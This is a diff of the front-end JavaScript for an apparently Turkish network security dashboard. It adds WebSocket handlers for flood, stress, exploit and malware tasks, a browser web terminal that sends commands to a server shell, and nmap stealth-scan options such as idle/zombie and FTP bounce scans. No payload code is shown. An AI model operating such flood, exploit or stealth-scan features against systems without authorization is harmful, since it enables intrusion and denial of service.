@@ -15,7 +15,16 @@ let charts        = {};
 let activeTasks   = {};
 let currentNmapProfile = 'quick';
 let floodJobId    = null;
+let floodTimer    = null;
 let continuousPingTimer = null;
+let currentVulnTask = null;
+let currentAuxTask  = null;
+let currentExploitTask = null;
+let currentRemoteTask = null;
+let currentSecurityTask = null;
+let currentThreatTask = null;
+let deviceUsageHistory = [];
+let deviceUsageTimer = null;
 
 // ── UTILS ────────────────────────────────────────────────────────────────────
 const $ = id => document.getElementById(id);
@@ -63,6 +72,15 @@ function btn(id, loading=false) {
     ? '<span class="sp"></span> Running...'
     : (el._orig||el.innerHTML);
   if(!loading) el._orig = null;
+}
+
+function stopBtn(id, disabled) {
+  const el=$(id); if(el) el.disabled = disabled;
+}
+
+async function cancelTask(taskId) {
+  if(!taskId) return { status:'not_found', task_id:null };
+  return await api(`/api/tasks/${encodeURIComponent(taskId)}`, {method:'DELETE'}) || { status:'error' };
 }
 
 // ── CONSOLE LOG ──────────────────────────────────────────────────────────────
@@ -300,25 +318,135 @@ function handleWS(msg) {
       addAlert(data); break;
     case 'packet_captured':
       addPacket(data); break;
+    case 'capture_started':
+      handleCaptureStarted(data); break;
+    case 'capture_stopped':
+      handleCaptureStopped(data); break;
+    case 'capture_error':
+      handleCaptureError(data); break;
+    case 'network_event':
+      addNetworkEvent(data); break;
     case 'nmap_complete':
+    case 'nmap_cancelled':
+    case 'nmap_error':
     case 'nmap_progress':
+    case 'nmap_port_found':
+    case 'nmap_audit':
       handleNmapWS(event, data); break;
+    case 'portscan_progress':
+      clog('port',`Port ${data.current_port} tarandı (${data.scanned||0}/${data.total||0})`,'info'); break;
+    case 'portscan_port_found':
+      clog('port',`Port ${data.port} açık (${data.service||'unknown'})`,'ok'); break;
+    case 'portscan_complete':
+      renderPortResults(data.results||data);
+      btn('port-btn',false);
+      const psb=$('port-stop-btn'); if(psb) psb.disabled=true;
+      currentPortScan=null;
+      break;
     case 'stress_progress':
       handleStressProgress(data); break;
     case 'stress_complete':
       handleStressComplete(data); break;
+    case 'stress_cancelled':
+      handleStressCancelled(data); break;
     case 'bandwidth_result':
       handleBandwidthResult(data); break;
+    case 'flood_progress':
+      handleFloodProgress(data); break;
     case 'flood_complete':
       handleFloodComplete(data); break;
+    case 'flood_cancelled':
+      handleFloodCancelled(data); break;
+    case 'exploit_progress':
+      handleExploitProgress(data); break;
     case 'exploit_complete':
       handleExploitComplete(data); break;
+    case 'exploit_cancelled':
+      handleExploitCancelled(data); break;
+    case 'remote_stage':
+      handleRemoteStage(data); break;
     case 'remote_scan_complete':
       handleRemoteComplete(data); break;
+    case 'remote_scan_cancelled':
+      handleRemoteCancelled(data); break;
     case 'vuln_scan_complete':
       handleVulnComplete(data); break;
+    case 'vuln_progress':
+    case 'vuln_finding':
+      handleVulnWS(event, data); break;
+    case 'vuln_cancelled':
+      handleVulnCancelled(data); break;
+    case 'vuln_deep_progress':
+      handleDeepProgress(data); break;
+    case 'vuln_deep_complete':
+      handleDeepComplete(data); break;
+    case 'vuln_deep_cancelled':
+      handleDeepCancelled(data); break;
+    case 'tool_complete':
+      handleToolComplete(data); break;
+    case 'tool_cancelled':
+      handleToolCancelled(data); break;
+    case 'dr_event':
+      handleDrEvent(data); break;
+    case 'dr_complete':
+      handleDrComplete(data); break;
+    case 'dr_cancelled':
+      handleDrCancelled(data); break;
+    case 'impact_progress':
+      handleImpactProgress(data); break;
+    case 'impact_complete':
+      handleImpactComplete(data); break;
+    case 'impact_cancelled':
+      handleImpactCancelled(data); break;
+    case 'malware_progress':
+      handleMalwareProgress(data); break;
+    case 'malware_complete':
+      handleMalwareComplete(data); break;
+    case 'malware_cancelled':
+      handleMalwareCancelled(data); break;
+    case 'msf_complete':
+    case 'aux_complete':
+      handleAuxComplete(data); break;
+    case 'aux_progress':
+      handleAuxProgress(data); break;
+    case 'aux_port_found':
+      handleAuxPortFound(data); break;
+    case 'msf_cancelled':
+      handleAuxCancelled(data); break;
     case 'security_result':
       handleSecurityResult(data); break;
+    case 'security_cancelled':
+      handleSecurityCancelled(data); break;
+    case 'threat_result':
+      handleThreatResult(data); break;
+    case 'threat_cancelled':
+      handleThreatCancelled(data); break;
+    case 'nessus_step':
+      handleNessusStep(data); break;
+    case 'nessus_progress':
+      handleNessusProgress(data); break;
+    case 'nessus_complete':
+      handleNessusComplete(data); break;
+    case 'nessus_cancelled':
+      handleNessusCancelled(data); break;
+    case 'nessus_error':
+      handleNessusError(data); break;
+    case 'assets_progress':
+      handleAssetsProgress(data); break;
+    case 'assets_complete':
+      handleAssetsComplete(data); break;
+    case 'assets_cancelled':
+      handleAssetsCancelled(data); break;
+    case 'assets_error':
+      handleAssetsError(data); break;
+    case 'compliance_progress':
+      handleComplianceProgress(data); break;
+    case 'compliance_complete':
+      handleComplianceComplete(data); break;
+    case 'compliance_cancelled':
+      handleComplianceCancelled(data); break;
+    case 'compliance_error':
+      handleComplianceError(data); break;
     case 'task_done':
     case 'task_stopped':
       delete activeTasks[data.task_id]; refreshTaskCount(); break;
@@ -330,6 +458,125 @@ function handleWS(msg) {
       if(data.network) updateNetworkDisplay(data.network);
       if(data.devices) updateDeviceList(data.devices.devices||[]); break;
   }
+}
+
+// ── WEB TERMINAL ─────────────────────────────────────────────────────────────
+let termWS = null;
+let termHistory = [];
+let termHistIdx = 0;
+
+function termStatus(text, kind) {
+  const el = document.querySelector('.terminal-status');
+  if(!el) return;
+  el.textContent = text;
+  el.style.color = kind === 'ok' ? 'var(--g)' : kind === 'err' ? 'var(--r)' : 'var(--td)';
+}
+
+function termAppend(text) {
+  const out = $('terminal-output');
+  if(!out) return;
+  out.textContent += text;
+  out.scrollTop = out.scrollHeight;
+}
+
+window.connectTerminal = function(force) {
+  if(termWS && (termWS.readyState === 0 || termWS.readyState === 1) && !force) return;
+  if(termWS) { try { termWS.onclose = null; termWS.close(); } catch(e) {} }
+
+  termAppend('\r\n[*] Terminal bağlantısı kuruluyor...\r\n');
+  termStatus('Bağlanıyor...', 'warn');
+
+  const proto = location.protocol === 'https:' ? 'wss:' : 'ws:';
+  try {
+    termWS = new WebSocket(`${proto}//${location.host}/terminal`);
+  } catch(e) {
+    termStatus('WS açılamadı', 'err');
+    termAppend(`\r\n[Hata: ${e.message}]\r\n`);
+    return;
+  }
+
+  termWS.onopen = () => termStatus('Shell başlatılıyor...', 'warn');
+
+  termWS.onmessage = ev => {
+    let msg;
+    try { msg = JSON.parse(ev.data); } catch(e) { termAppend(ev.data); return; }
+    if(msg.event === 'ready') {
+      termStatus(msg.message || 'Bağlı', 'ok');
+      termAppend(`\r\n[${msg.message || 'Terminal hazır'}]\r\n`);
+      const btn = $('terminal-stop-btn');
+      if(btn) btn.disabled = false;
+      const input = $('terminal-input');
+      if(input) input.focus();
+    } else if(msg.event === 'output') {
+      termAppend(msg.data || '');
+    } else if(msg.event === 'error') {
+      termStatus(msg.message || 'Hata', 'err');
+      termAppend(`\r\n[Hata: ${msg.message || 'bilinmiyor'}]\r\n`);
+    } else if(msg.event === 'closed') {
+      termStatus(msg.message || 'Kapatıldı', 'warn');
+      termAppend(`\r\n[${msg.message || 'Terminal kapatıldı'}]\r\n`);
+      const btn = $('terminal-stop-btn');
+      if(btn) btn.disabled = true;
+    }
+  };
+
+  termWS.onclose = () => {
+    termStatus('Bağlantı kapalı', 'warn');
+    const btn = $('terminal-stop-btn');
+    if(btn) btn.disabled = true;
+  };
+  termWS.onerror = () => termStatus('WS hatası', 'err');
+};
+
+window.clearTerminal = function() {
+  const out = $('terminal-output');
+  if(out) out.textContent = '';
+};
+
+window.stopTerminal = function() {
+  if(termWS && termWS.readyState === 1) {
+    try { termWS.send(JSON.stringify({ stop: true })); } catch(e) {}
+    setTimeout(() => { try { termWS.close(); } catch(e) {} }, 250);
+  } else if(termWS) {
+    try { termWS.close(); } catch(e) {}
+  }
+  termStatus('Durduruldu', 'warn');
+  const btn = $('terminal-stop-btn');
+  if(btn) btn.disabled = true;
+  clog('terminal', 'Terminal durduruldu', 'info');
+};
+
+function initTerminalInput() {
+  const input = $('terminal-input');
+  if(!input || input.dataset.bound) return;
+  input.dataset.bound = '1';
+
+  input.addEventListener('keydown', e => {
+    if(e.key === 'Enter') {
+      e.preventDefault();
+      const cmd = input.value;
+      if(cmd.trim()) { termHistory.push(cmd); termHistIdx = termHistory.length; }
+      input.value = '';
+      if(termWS && termWS.readyState === 1) {
+        termWS.send(JSON.stringify({ input: cmd + '\n' }));
+      } else {
+        termAppend('\r\n[Terminal bağlı değil — Yeniden Bağlan]\r\n');
+      }
+    } else if(e.key === 'ArrowUp') {
+      e.preventDefault();
+      if(termHistIdx > 0) { termHistIdx--; input.value = termHistory[termHistIdx] || ''; }
+    } else if(e.key === 'ArrowDown') {
+      e.preventDefault();
+      if(termHistIdx < termHistory.length - 1) { termHistIdx++; input.value = termHistory[termHistIdx] || ''; }
+      else { termHistIdx = termHistory.length; input.value = ''; }
+    }
+  });
+
+  const tab = document.querySelector('[data-tab="terminal"]');
+  if(tab) tab.addEventListener('click', () => {
+    if(!termWS || termWS.readyState === 2 || termWS.readyState === 3) window.connectTerminal();
+    setTimeout(() => { input.focus(); }, 120);
+  });
 }
 
 // ── METRICS POLL ─────────────────────────────────────────────────────────────
@@ -427,6 +674,72 @@ function updateNetworkDisplay(net) {
   // Network gelince hemen selector'ları doldur
   fillSelectors();
   drawTopologyMap();
+  loadInterfaces();
+}
+
+async function loadInterfaces() {
+  const sel=$('pkt-interface');
+  if(!sel) return;
+  try {
+    const data=await api('/api/network/interfaces');
+    const list=data?.interfaces||[];
+    const active=data?.active_interface || list.find(i=>i.is_active||i.default_route)?.name || '';
+    let html=`<option value="">Auto-detect${active?' ('+esc(active)+')':''}</option>`;
+    list.forEach(i=>{
+      const parts=[i.name];
+      if(i.ips?.length) parts.push(i.ips.join(', '));
+      if(i.default_route) parts.push('default');
+      if(i.is_active) parts.push('active');
+      html+=`<option value="${esc(i.name)}">${esc(parts.join(' — '))}</option>`;
+    });
+    sel.innerHTML=html;
+    setText('iface-count', `${list.length} arayüz`);
+    clog('capture',`Ağ arayüzleri yüklendi: ${list.map(i=>i.name).join(', ')||'yok'}`,'info');
+    loadCaptureStatus();
+  } catch(e) {
+    clog('capture',`Arayüz listesi alınamadı: ${e.message}`,'err');
+  }
+}
+window.loadInterfaces = loadInterfaces;
+
+async function loadCaptureStatus() {
+  const el=$('cap-status');
+  if(!el) return;
+  try {
+    const s=await api('/api/capture/status');
+    const backend=s?.backend || (s?.capabilities?.available||[])[0] || 'YOK';
+    const text = s?.capturing
+      ? `CANLI · ${backend} · ${s.interface||'default'}`
+      : (s?.error ? `HATA · ${backend}` : `HAZIR · ${backend}`);
+    el.textContent=text;
+    el.style.color = s?.capturing ? 'var(--g)' : (s?.error ? 'var(--r)' : 'var(--w)');
+    el.title=s?.capabilities?.message || s?.error || '';
+    if(s?.error) clog('capture',s.error,'err');
+    else if(s?.capabilities?.message && !s?.capabilities?.available?.length) clog('capture',s.capabilities.message,'warn');
+  } catch(e) {
+    el.textContent='HAZIRLIK HATASI';
+    el.style.color='var(--r)';
+  }
+}
+window.loadCaptureStatus = loadCaptureStatus;
+
+function handleCaptureStarted(data) {
+  const el=$('cap-status');
+  if(el) {
+    el.textContent=`CANLI · ${data.backend||'capture'} · ${data.interface||'default'}`;
+    el.style.color='var(--g)';
+  }
+  clog('capture',`Gerçek yakalama başladı: ${data.backend} · ${data.interface||'default'}${data.filter?' · '+data.filter:''}`,'ok');
+}
+function handleCaptureStopped() {
+  const el=$('cap-status');
+  if(el) { el.textContent='DURDU'; el.style.color='var(--w)'; }
+  clog('capture','Paket yakalama durduruldu','info');
+}
+function handleCaptureError(data) {
+  const el=$('cap-status');
+  if(el) { el.textContent='YAKALAMA HATASI'; el.style.color='var(--r)'; }
+  clog('capture',`Yakalama hatası: ${data.error||'bilinmiyor'}`,'err');
 }
 
 // ── DEVICE LIST ──────────────────────────────────────────────────────────────
@@ -505,6 +818,21 @@ window.quickScan = function(ip) {
 };
 
 // ── ALERTS ───────────────────────────────────────────────────────────────────
+function addNetworkEvent(ev) {
+  const eb = $('event-box-content');
+  if(!eb) return;
+  const item = document.createElement('div');
+  const type = ev.type||'info';
+  item.className = `event-item ${type.includes('error')?'error':type.includes('warn')?'warning':type.includes('device')?'device':'info'}`;
+  item.innerHTML = `<div class="event-time">${now()}</div><div class="event-msg">${esc(ev.message||ev.type||'')}</div>`;
+  const placeholder = eb.querySelector('.dim');
+  if(placeholder) placeholder.remove();
+  eb.insertBefore(item, eb.firstChild);
+  while(eb.children.length > 100) eb.removeChild(eb.lastChild);
+  const box = $('event-box');
+  if(box) box.style.display = 'block';
+}
+
 function addAlert(alert) {
   const sev = alert.severity||'info';
   const div = document.createElement('div');
@@ -519,24 +847,55 @@ function addAlert(alert) {
 // ── NETWORK DISCOVER ─────────────────────────────────────────────────────────
 window.refreshNetwork = async function() {
   const spinner = $('net-spinner');
+  const logEl = $('network-log');
   if(spinner) spinner.style.display='inline-block';
-  btn('net-status-box', true);
+  if(logEl) logEl.textContent = '[*] Network discovery başlatılıyor...\n';
   clog('network','Ağ keşfi başlatılıyor...','info');
 
-  const data = await api('/api/network/discover', {method:'POST', body:{}});
-  if(data?.task_id) {
-    clog('network','Keşif arka planda çalışıyor...','info');
-    // 5 saniye sonra network ve devices'ı çek
-    setTimeout(async () => {
-      const net = await api('/api/network');
-      if(net?.ip) updateNetworkDisplay(net);
-      const devs = await api('/api/devices');
-      if(Array.isArray(devs)) updateDeviceList(devs);
-      if(spinner) spinner.style.display='none';
-      clog('network','Keşif tamamlandı','ok');
-    }, 5000);
-  } else {
+  try {
+    const started = await api('/api/network/discover', {method:'POST', body:{}});
+    if(logEl) logEl.textContent += `[*] Görev: ${started?.task_id||'--'}\n`;
+
+    let attempts = 0;
+    const timer = setInterval(async () => {
+      attempts++;
+      try {
+        const [netRes, devs, tasks] = await Promise.all([
+          api('/api/network'), api('/api/devices'), api('/api/tasks')
+        ]);
+        const net = netRes?.network || netRes || {};
+        const list = Array.isArray(devs) ? devs : [];
+        if(net.ip) updateNetworkDisplay(net);
+        if(list.length) updateDeviceList(list);
+
+        if(logEl) {
+          let txt = '[*] Network discovery çalışıyor...\n';
+          txt += '[+] Network: ' + (net.ip||'--') + '/' + (net.cidr||24) + '\n';
+          txt += '[+] Gateway: ' + (net.gateway||'--') + '\n';
+          txt += '[+] Interface: ' + (net.interface||'--') + '\n';
+          txt += '[+] Cihaz sayısı: ' + list.length + '\n';
+          list.forEach(d => {
+            txt += '    ' + d.ip + '  MAC:' + (d.mac||'--') +
+                   '  Sahip:' + (d.owner||'--') +
+                   '  Tür:' + (d.device_type||d.type||'--') + '\n';
+          });
+          logEl.textContent = txt;
+        }
+
+        const running = (tasks?.active||[]).some(t => t.tool === 'network_discover');
+        if((!running && list.length) || attempts >= 30) {
+          clearInterval(timer);
+          if(spinner) spinner.style.display='none';
+          clog('network','Keşif tamamlandı (' + list.length + ' cihaz)','ok');
+        }
+      } catch(e) {
+        if(logEl) logEl.textContent += '[!] ' + e.message + '\n';
+      }
+    }, 2000);
+  } catch(e) {
     if(spinner) spinner.style.display='none';
+    clog('network','Keşif hatası: ' + e.message, 'err');
+    if(logEl) logEl.textContent += '[!] Error: ' + e.message + '\n';
   }
 };
 
@@ -544,12 +903,21 @@ window.refreshNetwork = async function() {
 window.startCapture = async function() {
   const iface = $('pkt-interface')?.value||'';
   const filter = $('pkt-filter')?.value||'';
-  const data = await api('/api/capture/start',{method:'POST',body:{interface:iface,filter,count:500}});
-  if(data) clog('capture','Capture başladı','ok');
+  const el=$('cap-status'); if(el) { el.textContent='BAŞLATILIYOR'; el.style.color='var(--w)'; }
+  try {
+    const data = await api('/api/capture/start',{method:'POST',body:{interface:iface,filter,count:500}});
+    if(data?.status==='error') throw new Error(data.error||'Yakalama başlatılamadı');
+    if(data) clog('capture',`Capture başladı · ${data.backend} · ${data.interface||'default'}${data.filter?' · '+data.filter:''}`,'ok');
+    loadCaptureStatus();
+  } catch(e) {
+    if(el) { el.textContent='YAKALAMA HATASI'; el.style.color='var(--r)'; }
+    clog('capture',`Capture başlatılamadı: ${e.message}`,'err');
+  }
 };
 
 window.stopCapture = async function() {
   await api('/api/capture/stop',{method:'POST'});
+  const el=$('cap-status'); if(el) { el.textContent='DURDU'; el.style.color='var(--w)'; }
   clog('capture','Capture durduruldu','info');
 };
 
@@ -592,6 +960,19 @@ function addPacket(pkt) {
 }
 
 // ── NMAP ─────────────────────────────────────────────────────────────────────
+window.loadNmapToolStatus = async function() {
+  try {
+    const d=await api('/api/tools/status')||{};
+    const t=d.nmap||{};
+    const text=t.available
+      ? `Nmap KURULU\nYol: ${t.path||'-'}\nSürüm: ${t.version||'-'}`
+      : `Nmap YOK — gerçek tarama çalışmaz (fail-closed)\n${d.note||''}`;
+    const el=$('nmap-tool-status'); if(el) el.textContent=text;
+  } catch(e) {
+    const el=$('nmap-tool-status'); if(el) el.textContent='Nmap durumu alınamadı: '+e.message;
+  }
+};
+
 window.selectNmapProfile = function(profile) {
   currentNmapProfile = profile;
   document.querySelectorAll('.nmap-profile-btn').forEach(b=>{
@@ -601,6 +982,48 @@ window.selectNmapProfile = function(profile) {
   if(customField) customField.style.display = profile==='custom'?'block':'none';
   const portMap={quick:'1-100',standard:'1-1000',full:'1-65535'};
   if(profile!=='custom') setVal('nmap-ports', portMap[profile]||'1-1000');
+};
+
+// Nmap Reference Guide teknik özetleri (nmap.org/book/man-port-scanning-techniques.html)
+const NMAP_TECH_INFO = {
+  syn: 'TCP SYN (-sS): Varsayılan. Yarım açık bağlantı; open / closed / filtered ayrımı yapar, tam TCP handshake tamamlanmaz.',
+  connect: 'TCP Connect (-sT): İşletim sisteminin connect() çağrısını kullanır. Raw packet yetkisi gerekmez; daha yavaş ve hedef loglarına düşer.',
+  udp: 'UDP (-sU): DNS/SNMP/DHCP gibi UDP servisleri. ICMP port-unreachable kapalıyı gösterir; yanıt yoksa open|filtered. -sV ile ayrım kolaylaşır.',
+  sctp_init: 'SCTP INIT (-sY): SCTP karşılığı SYN taraması; INIT-ACK açık, ABORT kapalı demektir. Çoğunlukla SS7/SIGTRAN sistemlerinde görülür.',
+  null: 'NULL (-sN): TCP bayrağı yok. RFC 793 uyan sistemlerde kapalı port RST döner, açık port sessiz kalır. Windows çoğunlukla yanlış sonuç verir.',
+  fin: 'FIN (-sF): Sadece FIN bayrağı. NULL/XMAS ile aynı mantık; açık port no-response, kapalı port RST.',
+  xmas: 'XMAS (-sX): FIN+PSH+URG bayrakları. Paket "Noel ağacı" gibi yanar; RFC 793 davranışına bağlıdır.',
+  ack: 'ACK (-sA): Açık port bulmaz; firewall kural haritası çıkarır. RST = unfiltered, yanıt yok/ICMP hata = filtered.',
+  window: 'Window (-sW): ACK gibidir ama RST TCP window alanına bakar. Bazı sistemlerde açık/kapalı ayrımı yapar; her sistemde güvenilmez.',
+  maimon: 'Maimon (-sM): FIN/ACK probu. BSD türevlerinde açık port paketi sessizce düşürür; diğer sistemlerde RST döner.',
+  custom: 'Custom (--scanflags): URG/ACK/PSH/RST/SYN/FIN birleşimi. Nmap temel tip olarak SYN kullanır; bayraklar tamamen sizin belirttiğiniz gibidir.',
+  sctp_cookie: 'SCTP COOKIE ECHO (-sZ): Açık port sessiz kalır, kapalı port ABORT döner. Açık ile filtered ayrımı yapılamaz.',
+  idle: 'Idle (-sI): Zombie hostun IP ID dizisini yan kanal olarak kullanır; hedefe kendi IP\'nizden paket gitmez. Zombie yetki kapsamında olmalı.',
+  protocol: 'IP Protocol (-sO): TCP/UDP portu değil, IP protokol numaraları taranır (ICMP, IGMP, TCP, UDP...). -p protokol numarası seçer.',
+  ftp_bounce: 'FTP Bounce (-b): Deprecated. Yetkili bir FTP relay üzerinden port tarar; çoğu modern sunucuda kapalıdır. Relay mutlaka yetki kapsamında olmalı.',
+  ping: 'Ping Sweep (-sn): Sadece host keşfi, port taraması yok. -P* probeleri ve --traceroute / host NSE ile birleştirilebilir.',
+  list: 'List Scan (-sL): Hedefe paket göndermez; sadece adres/host listesi ve ters DNS üretir. Port/OS/script seçenekleriyle birleşmez.'
+};
+
+window.updateNmapTechnique = function() {
+  const t = $('nmap-technique')?.value || 'syn';
+  const info = $('nmap-technique-info');
+  if (info) info.textContent = NMAP_TECH_INFO[t] || NMAP_TECH_INFO.syn;
+
+  const field = $('nmap-extra-field');
+  const label = $('nmap-extra-label');
+  const input = $('nmap-extra-value');
+  let key = '', labelText = '', placeholder = '';
+  if (t === 'idle') {
+    key = 'zombie'; labelText = 'Zombie host [:probe port] (-sI)'; placeholder = '192.168.1.10:80';
+  } else if (t === 'ftp_bounce') {
+    key = 'relay'; labelText = 'FTP relay (-b)'; placeholder = 'anonymous:-wwwuser@192.168.1.5:21';
+  } else if (t === 'custom') {
+    key = 'scanflags'; labelText = 'TCP bayrakları (--scanflags)'; placeholder = 'URGACKPSHRSTSYNFIN';
+  }
+  if (field) field.style.display = key ? 'block' : 'none';
+  if (label) label.textContent = labelText;
+  if (input) { input.dataset.key = key; input.placeholder = placeholder; }
 };
 
 window.startNmapScan = async function() {
@@ -615,20 +1038,58 @@ window.startNmapScan = async function() {
     ? ($('nmap-ports')?.value||'1-1000')
     : (portMap[currentNmapProfile]||'1-1000');
 
+  const technique = $('nmap-technique')?.value||'syn';
+  const extraInput = $('nmap-extra-value');
+  const extraKey = extraInput?.dataset?.key||'';
+  const extraValue = extraInput?.value?.trim()||'';
+  if(['idle','ftp_bounce','custom'].includes(technique) && !extraValue) {
+    alert('Bu teknik için ek parametre gerekli: ' + ($('nmap-extra-label')?.textContent||'parametre'));
+    return;
+  }
+  const probeMap={
+    'nmap-disc-syn':'syn', 'nmap-disc-ack':'ack', 'nmap-disc-udp':'udp',
+    'nmap-disc-sctp':'sctp', 'nmap-disc-icmp-echo':'icmp_echo',
+    'nmap-disc-icmp-ts':'icmp_timestamp', 'nmap-disc-icmp-mask':'icmp_mask',
+    'nmap-disc-proto':'protocol'
+  };
+  const discoveryProbes=Object.keys(probeMap).filter(id=>$(id)?.checked).map(id=>probeMap[id]);
+
   btn('nmap-btn',true);
+  const stopBtn=$('nmap-stop-btn'); if(stopBtn) stopBtn.disabled=false;
   setText('nmap-status','Scanning');
   setText('nmap-ports-found','0');
   setProgress('nmap-progress',0);
   setHTML('nmap-results','<div style="padding:32px;text-align:center;color:var(--td)"><span class="sp"></span> Scanning...</div>');
-  setHTML('nmap-scan-info',`Scanning ${target} | ports: ${ports}`);
+  setHTML('nmap-scan-info',`Scanning ${target} | technique: ${technique} | ports: ${ports}`);
 
-  clog('nmap',`Scan başladı: ${target} | ${ports}`,'info');
+  clog('nmap',`Scan başladı: ${target} | ${technique} | ${ports}`,'info');
 
   const data = await api('/api/nmap/scan',{method:'POST',body:{
     target, ports,
-    os_detect: $('nmap-os')?.checked||false,
-    script_scan: $('nmap-scripts')?.checked||false,
-    timeout:2, delay:0.01
+    scan_type: technique,
+    zombie: extraKey==='zombie' ? extraValue : undefined,
+    relay: extraKey==='relay' ? extraValue : undefined,
+    scanflags: extraKey==='scanflags' ? extraValue : undefined,
+    combine_udp: $('nmap-combine-udp')?.checked===true,
+    combine_sctp: $('nmap-combine-sctp')?.checked===true,
+    discovery_probes: discoveryProbes,
+    discovery_ports: $('nmap-discovery-ports')?.value?.trim()||'80,443',
+    discovery_udp_ports: $('nmap-discovery-udp-ports')?.value?.trim()||'40125',
+    discovery_sctp_ports: '80',
+    discovery_protocols: $('nmap-discovery-protocols')?.value?.trim()||'1,2,4',
+    ping_only: $('nmap-disc-ping-only')?.checked===true,
+    disable_arp_ping: $('nmap-disc-no-arp')?.checked===true,
+    host_discovery: $('nmap-host-discovery')?.checked !== false,
+    os_detect: $('nmap-os')?.checked !== false,
+    service_scan: $('nmap-service')?.checked !== false,
+    script_scan: $('nmap-scripts')?.checked !== false,
+    security_audit: $('nmap-audit')?.checked !== false,
+    traceroute: $('nmap-traceroute')?.checked === true,
+    reason: $('nmap-reason')?.checked !== false,
+    timing: $('nmap-timing')?.value||'4',
+    max_rate: $('nmap-max-rate')?.value||'',
+    max_retries: $('nmap-max-retries')?.value||'',
+    timeout: parseInt($('nmap-timeout')?.value||180)
   }});
 
   if(data?.scan_id) {
@@ -636,13 +1097,32 @@ window.startNmapScan = async function() {
     pollNmap(data.scan_id);
   } else {
     btn('nmap-btn',false);
+    const reason=data?.error||data?.reason||'bilinmeyen hata';
     setText('nmap-status','Error');
+    setHTML('nmap-results',`<div style="padding:24px;color:var(--r)">Nmap başlatılamadı: ${esc(reason)}</div>`);
+    setHTML('nmap-scan-info',`Hata: ${esc(reason)}`);
+    clog('nmap',`Nmap başlatılamadı: ${reason}`,'err');
   }
+};
+
+window.stopNmapScan = async function() {
+  const btn = $('nmap-stop-btn');
+  if(btn) btn.disabled = true;
+  // Find active scan id
+  const keys = Object.keys(activeTasks||{});
+  let scanId = null;
+  for(const k of keys) { if(activeTasks[k]?.tool==='nmap') { scanId=k; break; } }
+  if(!scanId) { clog('nmap','No active scan to stop','warn'); return; }
+  await api(`/api/nmap/cancel/${scanId}`, {method:'POST'});
+  const nmapBtn = $('nmap-btn');
+  if(nmapBtn) nmapBtn.disabled = false;
+  setText('nmap-status','Durduruldu');
+  clog('nmap','⏹ Scan durduruluyor...','warn');
 };
 
 window.scanCurrentNetwork = function() {
   if(!network) { alert('Önce "Discover Network" yapın'); return; }
-  setVal('nmap-target', network.network+'/24');
+  setVal('nmap-target', network.gateway||network.ip);
   selectNmapProfile('standard');
   window.startNmapScan();
 };
@@ -651,13 +1131,24 @@ async function pollNmap(scanId) {
   const interval = setInterval(async()=>{
     const r = await api(`/api/nmap/status/${scanId}`);
     if(!r) return;
-    if(r.status==='completed'||r.status==='error') {
+    if(r.status==='completed'||r.status==='error'||r.status==='cancelled') {
       clearInterval(interval);
       btn('nmap-btn',false);
-      setText('nmap-status', r.status==='completed'?'Done':'Error');
-      setProgress('nmap-progress',100);
-      if(r.open_ports) renderNmapResults(r);
+      const stopBtn=$('nmap-stop-btn'); if(stopBtn) stopBtn.disabled=true;
+      if(r.status==='cancelled') {
+        setText('nmap-status','Durduruldu');
+      } else if(r.status==='error') {
+        setText('nmap-status','Error: '+(r.error||'unknown'));
+        setHTML('nmap-results',`<div style="padding:24px;color:var(--r)">Nmap hatası: ${esc(r.error||'unknown')}</div>`);
+        setHTML('nmap-scan-info',JSON.stringify({error:r.error,detail:r.detail},null,2));
+        clog('nmap','Scan error: '+(r.error||'unknown'),'err');
+      } else {
+        setText('nmap-status','Done');
+        setProgress('nmap-progress',100);
+        if(r.open_ports) renderNmapResults(r);
+      }
       delete activeTasks[scanId];
+      refreshTaskCount();
     }
   }, 2000);
 }
@@ -666,7 +1157,35 @@ function handleNmapWS(event, data) {
   if(event==='nmap_progress') {
     setProgress('nmap-progress', data.progress||0);
     setText('nmap-status','Scanning');
-    clog('nmap',`Port ${data.scanned||0}/${data.total||0} tarandı`,'info');
+    const stage = data.stage ? String(data.stage).toUpperCase() : 'SCAN';
+    setText('nmap-stage', stage + (data.detail ? ' — ' + data.detail : ''));
+    const cp = data.current_port || data.scanned || 0;
+    clog('nmap',`[${stage}] ${data.detail||`Port ${cp} tarandı (${data.scanned||0}/${data.total||0})`}`,'info');
+  }
+  if(event==='nmap_audit') {
+    renderNmapAudit(data);
+    clog('nmap',`Güvenlik denetimi: ${data.summary?.total||0} bulgu, skor ${data.summary?.score??'-'}`,'warn');
+  }
+  if(event==='nmap_port_found') {
+    clog('nmap',`Açık port: ${data.port} (${data.service||'unknown'})`,'ok');
+  }
+  if(event==='nmap_error') {
+    btn('nmap-btn',false);
+    const sb=$('nmap-stop-btn'); if(sb) sb.disabled=true;
+    setText('nmap-status','Error: '+(data.error||'unknown'));
+    setHTML('nmap-results',`<div style="padding:24px;color:var(--r)">Nmap hatası: ${esc(data.error||'unknown')}</div>`);
+    setHTML('nmap-scan-info',JSON.stringify(data.detail||{},null,2));
+    if(data.scan_id) { delete activeTasks[data.scan_id]; refreshTaskCount(); }
+    clog('nmap','Nmap hatası: '+(data.error||'unknown'),'err');
+  }
+  if(event==='nmap_cancelled') {
+    btn('nmap-btn',false);
+    const sb=$('nmap-stop-btn'); if(sb) sb.disabled=true;
+    setText('nmap-status','Durduruldu');
+    setHTML('nmap-results','<div style="padding:32px;text-align:center;color:var(--td)">⏹ Scan durduruldu</div>');
+    setHTML('nmap-scan-info',`Scan durduruldu${data.results?.target ? ' | '+data.results.target : ''}`);
+    clog('nmap','⏹ Scan durduruldu','warn');
+    if(data.scan_id) { delete activeTasks[data.scan_id]; refreshTaskCount(); }
   }
   if(event==='nmap_complete') {
     btn('nmap-btn',false);
@@ -677,37 +1196,93 @@ function handleNmapWS(event, data) {
   }
 }
 
+function renderNmapAudit(data) {
+  const vulns = data.vulnerabilities||[];
+  const el=$('nmap-audit-result');
+  if(!el) return;
+  if(!vulns.length) { el.textContent='No security findings.'; return; }
+  el.innerHTML = `<div style="margin-bottom:10px;color:var(--w)">Risk score: ${data.summary?.score??'-'} | Findings: ${vulns.length}</div>` +
+    vulns.map(v=>`
+      <div class="al al-${v.severity||'info'}" style="margin-bottom:8px">
+        <div class="al-t">${v.port||'?'}/tcp — ${esc(v.title||'')} [${esc(v.severity||'info')}] ${v.cve?esc(v.cve):''}</div>
+        <div class="al-d">${esc(v.description||'')}</div>
+        <div class="al-d" style="color:var(--td)">Kanıt: ${esc(v.evidence||'')}</div>
+        <div class="al-d" style="color:var(--g)">Çözüm: ${esc(v.remediation||'')}</div>
+      </div>
+    `).join('');
+}
+
+function renderHostDiscovery(data) {
+  const el=$('nmap-host-result');
